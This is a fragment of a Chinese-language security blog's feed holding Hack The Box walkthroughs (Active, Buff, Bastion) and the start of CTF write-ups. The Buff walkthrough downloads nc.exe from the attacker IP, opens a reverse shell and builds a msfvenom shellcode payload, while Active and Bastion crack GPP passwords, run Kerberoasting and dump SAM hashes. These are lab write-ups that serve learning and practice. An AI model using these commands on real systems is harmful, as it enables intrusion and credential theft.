+&lt;p&gt;OnCollision/OnTrigger 系列：發生碰撞時會呼叫的 Function，呼叫時機會因後綴不同而有所不同&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;看完 Script 就可以知道這個 Ball 大概在幹嘛&lt;br /&gt;
+--&amp;gt; 開始時生成一次叫做 self 的 GameObject，之後在落地前每隔 0.4 秒生成一次&lt;/p&gt;
+&lt;h2&gt;其他你要知道的事&lt;/h2&gt;
+&lt;h3&gt;Mono V.S. IL2CPP&lt;/h3&gt;
+&lt;p&gt;開發完成後需要 Build&lt;br /&gt;
+接下來講講 Unity 的兩種 Build 方法： Mono、IL2CPP&lt;/p&gt;
+&lt;p&gt;廢話就不講了，簡單講就是 Mono Build 可以直接用 DnSpy 一刀殺進去，而 IL2CPP 不行&lt;br /&gt;
+具體來說怎麼用 DnSpy 反編譯就是下一篇的內容了&lt;/p&gt;
+&lt;p&gt;不過預設選項是 Mono，所以看到是 Unity 就可以 DnSpy 啟動了
+&lt;img src=&quot;image-5.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;CheatEngine&lt;/h3&gt;
+&lt;p&gt;配著用有奇效，但如果用 CE 就能輕易解決的事就不需要搞些花里胡哨的&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;下篇會是如何反編譯 Mono/IL2CPP Build&lt;/p&gt;
+&lt;h2&gt;AssetStudio 查看 Assets&lt;/h2&gt;
+&lt;p&gt;AssetStudio 可以拿來拆音訊圖片等等的，特定情況可能會需要&lt;/p&gt;
+&lt;p&gt;Load 遊戲資料夾
+&lt;img src=&quot;image-11.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;不過這個 App 沒什麼能拆，就拿預設的東西當例子&lt;br /&gt;
+在 Assets List 就可以預覽，右鍵可以導出&lt;br /&gt;
+&lt;img src=&quot;image-12.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Active Walkthrough</title><link>https://flydragonw.github.io/posts/htb_active/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_active/</guid><description>Active Write-up w/o Metasploit</description><pubDate>Tue, 14 May 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_active&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Active，難度是 Easy 也是 AD Track 的第三台&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;Extract password from Group Policy Preferences XML file&lt;/li&gt;
+&lt;li&gt;Kerberoasting&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.6&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.100&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.100
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT      STATE SERVICE       VERSION
+53/tcp    open  domain        Microsoft DNS 6.1.7601 (1DB15D39) (Windows Server 2008 R2 SP1)
+| dns-nsid: 
+|_  bind.version: Microsoft DNS 6.1.7601 (1DB15D39)
+88/tcp    open  kerberos-sec  Microsoft Windows Kerberos (server time: 2024-05-14 00:43:40Z)
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp   open  ldap          Microsoft Windows Active Directory LDAP (Domain: active.htb, Site: Default-First-Site-Name)
+445/tcp   open  microsoft-ds?
+464/tcp   open  kpasswd5?
+593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  tcpwrapped
+3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: active.htb, Site: Default-First-Site-Name)
+3269/tcp  open  tcpwrapped
+49152/tcp open  msrpc         Microsoft Windows RPC
+49153/tcp open  msrpc         Microsoft Windows RPC
+49154/tcp open  msrpc         Microsoft Windows RPC
+49155/tcp open  msrpc         Microsoft Windows RPC
+49157/tcp open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+49158/tcp open  msrpc         Microsoft Windows RPC
+49165/tcp open  msrpc         Microsoft Windows RPC
+Service Info: Host: DC; OS: Windows; CPE: cpe:/o:microsoft:windows_server_2008:r2:sp1, cpe:/o:microsoft:windows
+
+Host script results:
+|_clock-skew: -5m10s
+| smb2-time: 
+|   date: 2024-05-14T00:44:38
+|_  start_date: 2024-05-12T14:12:52
+| smb2-security-mode: 
+|   2.1: 
+|_    Message signing enabled and required
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;值得關注的有 domain, kerberos, ldap 以及 smb&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;smb&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;smbclient -N -L \\\\10.10.10.100\\
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Sharename       Type      Comment
+---------       ----      -------
+ADMIN$          Disk      Remote Admin
+C$              Disk      Default share
+IPC$            IPC       Remote IPC
+NETLOGON        Disk      Logon server share 
+Replication     Disk      
+SYSVOL          Disk      Logon server share 
+Users           Disk
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;smbmap -H 10.10.10.100
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Disk                        Permissions     Comment
+----                        -----------     -------
+ADMIN$                      NO ACCESS       Remote Admin
+C$                          NO ACCESS       Default share
+IPC$                        NO ACCESS       Remote IPC
+NETLOGON                    NO ACCESS       Logon server share 
+Replication                 READ ONLY
+SYSVOL                      NO ACCESS       Logon server share 
+Users                       NO ACCESS
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;Replication 有開匿名&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smbclient -N -L \\\\10.10.10.100\\Replication
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;翻一下到這個路徑拿到 &lt;code&gt;Groups.xml&lt;/code&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smb: \active.htb\Policies\{31B2F340-016D-11D2-945F-00C04FB984F9}\MACHINE\Preferences\Groups\&amp;gt; get Groups.xml
+&lt;/code&gt;&lt;/pre&gt;
+&lt;ol&gt;
+&lt;li&gt;ldap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;ldapsearch -H ldap://10.10.10.100 -x -s base namingcontexts
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;dn:
+namingContexts: DC=active,DC=htb
+namingContexts: CN=Configuration,DC=active,DC=htb
+namingContexts: CN=Schema,CN=Configuration,DC=active,DC=htb
+namingContexts: DC=DomainDnsZones,DC=active,DC=htb
+namingContexts: DC=ForestDnsZones,DC=active,DC=htb
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;嘗試 AS-REP-Roasting&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;impacket-GetNPUsers active.htb/ -dc-ip 10.10.10.100 -request
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;失敗&lt;/p&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;嘗試用這個工具解出 &lt;code&gt;Groups.xml&lt;/code&gt; 密碼&lt;br /&gt;
+https://github.com/t0thkr1s/gpp-decrypt
+&lt;img src=&quot;image.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;嘗試用 evil-winrm 連上主機&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;evil-winrm -i 10.10.10.100 -u SVC_TGS -p GPPstillStandingStrong2k18
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;失敗了&lt;/p&gt;
+&lt;p&gt;smbmap + credential 再列舉一次&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smbmap -H 10.10.10.100 -u SVC_TGS -p GPPstillStandingStrong2k18
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image-1.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;再用 smbclient 連上去&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smbclient \\\\10.10.10.100\\Users -U SVC_TGS%GPPstillStandingStrong2k18
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;到桌面就可以拿到 flag 了&lt;/p&gt;
+&lt;h2&gt;Privilege Escalation&lt;/h2&gt;
+&lt;p&gt;有 kerberos，嘗試一下 Kerberoasting&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;impacket-GetUserSPNs active.htb/SVC_TGS:GPPstillStandingStrong2k18 -dc-ip 10.10.10.100 -request
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;查到這篇&lt;br /&gt;
+https://github.com/ivanitlearning/CTF-Repos/blob/master/HTB/Sauna/Kerberoasting-HSmith.md&lt;/p&gt;
+&lt;p&gt;笑死是 AD track 前一台的文&lt;/p&gt;
+&lt;p&gt;沒想到是跟時間有關&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo ntpdate 10.10.10.100
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;重送一次就拿到 password hash 了&lt;br /&gt;
+&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;用 john + rockyou crack&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smbclient \\\\10.10.10.100\\Users -U Administrator%Ticketmaster1968
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;一樣到桌面就拿到 flag 了&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;終於完成 Tj Null&apos;s List 的 PWK V1，總共打了 30 個 box，有些評分太低的我就沒打了&lt;br /&gt;
+當初參加 CODE 的時候隊友用 Metasploit 很帥，結果現在都在學不用 Metasploit 解題 ==&lt;br /&gt;
+本來是想一天打一台，結果四個月只打了 30 台，話還是不要說太滿。&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Buff Walkthrough</title><link>https://flydragonw.github.io/posts/htb_buff/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_buff/</guid><description>Buff Write-up w/o Metasploit</description><pubDate>Sat, 11 May 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_buff&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Buff，難度是 Easy&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;msfvenom shellcode&lt;/li&gt;
+&lt;li&gt;chisel port forwarding&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.3&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.134&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.198 
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT     STATE SERVICE VERSION
+8080/tcp open  http    Apache httpd 2.4.43 ((Win64) OpenSSL/1.1.1g PHP/7.4.6)
+| http-open-proxy: Potentially OPEN proxy.
+|_Methods supported:CONNECTION
+|_http-title: mrb3n&apos;s Bro Hut
+|_http-server-header: Apache/2.4.43 (Win64) OpenSSL/1.1.1g PHP/7.4.6
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;8080 port 上有個網頁&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;gobuster&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;gobuster dir -u http://10.10.10.198:8080 -w /usr/share/wordlists/dirbuster/directory-list-lowercase-2.3-medium.txt -t 20
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;/img                  (Status: 301) [Size: 341] [--&amp;gt; http://10.10.10.198:8080/img/]
+/profile              (Status: 301) [Size: 345] [--&amp;gt; http://10.10.10.198:8080/profile/]                                                                          
+/upload               (Status: 301) [Size: 344] [--&amp;gt; http://10.10.10.198:8080/upload/]
+/license              (Status: 200) [Size: 18025]
+/examples             (Status: 503) [Size: 1058]
+/include              (Status: 301) [Size: 345] [--&amp;gt; http://10.10.10.198:8080/include/]                                                                                     
+/licenses             (Status: 403) [Size: 1203]
+/att                  (Status: 301) [Size: 341] [--&amp;gt; http://10.10.10.198:8080/att/]
+/%20                  (Status: 403) [Size: 1044]
+/ex                   (Status: 301) [Size: 340] [--&amp;gt; http://10.10.10.198:8080/ex/]
+/*checkout*           (Status: 403) [Size: 1044]
+/boot                 (Status: 301) [Size: 342] [--&amp;gt; http://10.10.10.198:8080/boot/]
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;沒看到甚麼有趣的&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;website&lt;br /&gt;
+&lt;img src=&quot;image.png&quot; alt=&quot;alt text&quot; /&gt;
+看到登入欄位先試 SQLi，但失敗了&lt;br /&gt;
+逛一下網站看到這個&lt;br /&gt;
+&lt;img src=&quot;image-1.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;拿到一個超像亂取名字的 framework&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;Gym Management Software 1.0 
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;查到這個 RCE 腳本&lt;br /&gt;
+https://www.exploit-db.com/exploits/48506&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;python2 exploit.py http://10.10.10.198:8080/
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;直接拿到 user shell 了
+&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;彈個 revshell 方便後面提權&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;powershell -c &quot;(new-object System.Net.WebClient).DownloadFile(&apos;http://10.10.16.3:8000/nc.exe&apos;, &apos;nc.exe&apos;)&quot;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;nc.exe -e cmd.exe 10.10.16.3 4444
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;Privilege Escalation&lt;/h2&gt;
+&lt;p&gt;在 &lt;code&gt;C:\Users\shaun\Downloads&lt;/code&gt; 有個 &lt;code&gt;CloudMe_1112.exe&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;CloudMe 1.11.2 有 BOF 漏洞&lt;br /&gt;
+https://www.exploit-db.com/exploits/48389&lt;br /&gt;
+不過現在的 shell code 是打開小算盤 XD&lt;br /&gt;
+用 &lt;code&gt;netstat&lt;/code&gt; 可以看到 PoC 所需的 8888 port 是打開的&lt;br /&gt;
+（有 service 聽在 127.0.0.1:8888）&lt;/p&gt;
+&lt;p&gt;照著 exploit 裡附的指令依樣畫葫蘆一下
+原本是這樣&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;msfvenom -a x86 -p windows/exec CMD=calc.exe -b &apos;\x00\x0A\x0D&apos; -f python
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;修改一下&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;msfvenom -a x86 -p windows/exec CMD=&apos;C:\xampp\htdocs\gym\upload\nc.exe -e cmd.exe 10.10.16.3 1234&apos; -b &apos;\x00\x0A\x0D&apos; -f python -v payload
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;em&gt;-v payload 是指定輸出的變數名稱，我就和 exploit 一樣取 payload&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;Exploit 準備完成之後還需要做 port forwarding 把 127.0.0.1:8888 轉發出去&lt;br /&gt;
+這邊用的是 chisel 來做&lt;br /&gt;
+https://github.com/jpillora/chisel&lt;/p&gt;
+&lt;p&gt;先上傳 windows 版本到靶機上&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;powershell -c &quot;(new-object System.Net.WebClient).DownloadFile(&apos;http://10.10.16.3:8000/chisel_windows_x64.exe&apos;, &apos;chisel_windows_x64.exe&apos;)&quot;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;在 kali 上打開 server&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;./chisel_linux server -p 6666 --reverse
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;在靶機上轉發 port&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;.\chisel_windows_x64.exe client 10.10.16.3:6666 R:8888:localhost:8888
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;執行改過 payload 的腳本之後可以收到 root shell&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Bastion Walkthrough</title><link>https://flydragonw.github.io/posts/htb_bastion/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_bastion/</guid><description>Bastion Write-up w/o Metasploit</description><pubDate>Fri, 10 May 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_bastion&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Bastion，難度是 Easy&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;Mount smb to kali&lt;/li&gt;
+&lt;li&gt;Extract password from SAM and SYSTEM (.vhd file)&lt;/li&gt;
+&lt;li&gt;Insecure mRemoteNG&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.2&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.134&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.134
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT    STATE SERVICE      VERSION
+22/tcp  open  ssh          OpenSSH for_Windows_7.9 (protocol 2.0)
+| ssh-hostkey: 
+|   2048 3a:56:ae:75:3c:78:0e:c8:56:4d:cb:1c:22:bf:45:8a (RSA)
+|   256 cc:2e:56:ab:19:97:d5:bb:03:fb:82:cd:63:da:68:01 (ECDSA)
+|_  256 93:5f:5d:aa:ca:9f:53:e7:f2:82:e6:64:a8:a3:a0:18 (ED25519)
+135/tcp open  msrpc        Microsoft Windows RPC
+139/tcp open  netbios-ssn  Microsoft Windows netbios-ssn
+445/tcp open  microsoft-ds Windows Server 2016 Standard 14393 microsoft-ds
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb-security-mode: 
+|   account_used: guest
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+| smb-os-discovery: 
+|   OS: Windows Server 2016 Standard 14393 (Windows Server 2016 Standard 6.3)
+|   Computer name: Bastion
+|   NetBIOS computer name: BASTION\x00
+|   Workgroup: WORKGROUP\x00
+|_  System time: 2024-05-09T07:55:56+02:00
+| smb2-time: 
+|   date: 2024-05-09T05:56:00
+|_  start_date: 2024-05-09T05:48:18
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled but not required
+|_clock-skew: mean: -44m56s, deviation: 1h09m16s, median: -4m57s
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;看起來是要玩 smb&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;smbclient&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;先看有哪些 Share&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smbclient -N -L \\\\10.10.10.134\\
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Sharename       Type      Comment
+---------       ----      -------
+ADMIN$          Disk      Remote Admin
+Backups         Disk      
+C$              Disk      Default share
+IPC$            IPC       Remote IPC
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;有個 Backups&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smbclient -N \\\\10.10.10.134\\Backups
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;連上之後逛一下找到這個路徑，裡面有兩個 &lt;code&gt;.vhd&lt;/code&gt; 檔案，用 get 載下來&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smb: \WindowsImageBackup\L4mpje-PC\Backup 2019-02-22 124351\&amp;gt;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;9b9cfbc4-369e-11e9-a17c-806e6f6e6963.vhd&lt;/code&gt; 這個檔案很大&lt;br /&gt;
+載很久才載完，所以先看這個&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;7z x 9b9cfbc4-369e-11e9-a17c-806e6f6e6963.vhd
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;直接 segmentation fault&lt;br /&gt;
+不過有些檔案已經解出來了，但 &lt;code&gt;Windows\System32\config&lt;/code&gt; 底下沒有 SAM 跟 SYSTEM&lt;br /&gt;
+另一個檔案就可以解出來，但沒看到什麼特別的東西&lt;/p&gt;
+&lt;p&gt;查了一下看到這篇文章&lt;br /&gt;
+https://infinitelogins.com/2020/12/11/how-to-mount-extract-password-hashes-vhd-files/&lt;br /&gt;
+照著做嘗試 mount vhd 到 kali 上&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo apt install libguestfs-tools -y
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;sudo mkdir /mnt/vhd
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;guestmount --add 9b9cfbc4-369e-11e9-a17c-806e6f6e6963.vhd --inspector --ro -v /mnt/vhd
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;做完之後 &lt;code&gt;/mnt/vhd&lt;/code&gt; 還是空的，推測一開始就沒有載完整&lt;br /&gt;
+嘗試直接從 target mount 過來&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo mount -t cifs //10.10.10.134/backups /mnt/backups -o user=,password=
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;成功了！
+&lt;img src=&quot;image.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;接下來再 mount vhd&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo guestmount --add 9b9cfbc4-369e-11e9-a17c-806e6f6e6963.vhd --inspector --ro -v /mnt/vhd
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;image-1.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;複製 SAM 跟 SYSTEM 出來&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo cp vhd/Windows/System32/config/SAM ~/HTB/machine/Bastion
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;sudo cp vhd/Windows/System32/config/SYSTEM ~/HTB/machine/Bastion
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;dump 出 password hash&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;samdump2 SYSTEM SAM
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;*disabled* Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+*disabled* Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+L4mpje:1000:aad3b435b51404eeaad3b435b51404ee:26112010952d963c8dc4217daec986d9:::
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;丟 crackstation
+&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;
+拿到 L4mpje 的 password&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;bureaulampje
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;拿到 user shell
+&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;Privilege Escalation&lt;/h2&gt;
+&lt;p&gt;沒有權限下 systeminfo，開的權限不知道有什麼提權的招&lt;br /&gt;
+&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;不過 Program Files (x86) 裡面有 mRemoteNG&lt;/p&gt;
+&lt;p&gt;在 &lt;code&gt;C:\Users\L4mpje\AppData\Roaming\mRemoteNG\confCons.xml&lt;/code&gt; 裡面會有 admin 的 password&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;&amp;lt;Node Name=&quot;DC&quot; Type=&quot;Connection&quot; Descr=&quot;&quot; Icon=&quot;mRemoteNG&quot; Panel=&quot;General&quot; Id=&quot;50
+0e7d58-662a-44d4-aff0-3a4f547a3fee&quot; Username=&quot;Administrator&quot; Domain=&quot;&quot; Password=&quot;aEWNF
+V5uGcjUHF0uS17QTdT9kVqtKCPeoC0Nw5dmaPFjNQ2kt/zO5xDqE4HdVmHAowVRdC7emf7lWWA10dQKiw==&quot; H
+ostname=&quot;127.0.0.1&quot; ......
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;看起來像 base64 但解出來是亂碼，再查一下找到這個&lt;br /&gt;
+https://github.com/haseebT/mRemoteNG-Decrypt&lt;/p&gt;
+&lt;p&gt;用這個腳本解出密碼
+&lt;img src=&quot;image-5.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;連上後取得 admin shell
+&lt;img src=&quot;image-6.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+</content:encoded></item><item><title>THJCC CTF Write-ups</title><link>https://flydragonw.github.io/posts/thjcc_writeup/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/thjcc_writeup/</guid><description>Write-ups of my challenges in THJCC CTF</description><pubDate>Mon, 06 May 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.thjcc_writeup&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這篇會有我負責的題目的官方解答（預期解）&lt;/p&gt;
+&lt;p&gt;&lt;a href=&quot;https://github.com/FlyDragonW/THJCC_CTF&quot;&gt;題目原始碼和解題人數&lt;/a&gt;&lt;/p&gt;
+&lt;p&gt;感覺沒甚麼人解我的題目QQ&lt;/p&gt;
+&lt;h2&gt;⚾&lt;/h2&gt;
+&lt;p&gt;一個棒球小遊戲，可以把關鍵的判斷 patch 掉或是直接跳到 &lt;code&gt;flag()&lt;/code&gt;&lt;br /&gt;
+兩種做法都蠻直觀的，當然也可以直接去逆 &lt;code&gt;flag()&lt;/code&gt;，比較麻煩就是了。
+&lt;img src=&quot;image.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;只要能進到 &lt;code&gt;miss()&lt;/code&gt; 的分支就會呼叫 &lt;code&gt;flag()&lt;/code&gt;&lt;br /&gt;
+簡單反轉兩個條件跳轉指令就可以了&lt;br /&gt;
+&lt;img src=&quot;image-1.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;修改後再次執行即可取得 flag&lt;br /&gt;
+&lt;img src=&quot;image-2.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;Not Apple&lt;/h2&gt;
+&lt;p&gt;又一個毫無新意的 Android 題目，沒啦想說出個用工具就可以秒解的題目，結果大家都卡在 flag format&lt;/p&gt;
+&lt;p&gt;jadx 反編譯可以拿到部分 flag，看提示可以知道這裡用了 string resource 的語法
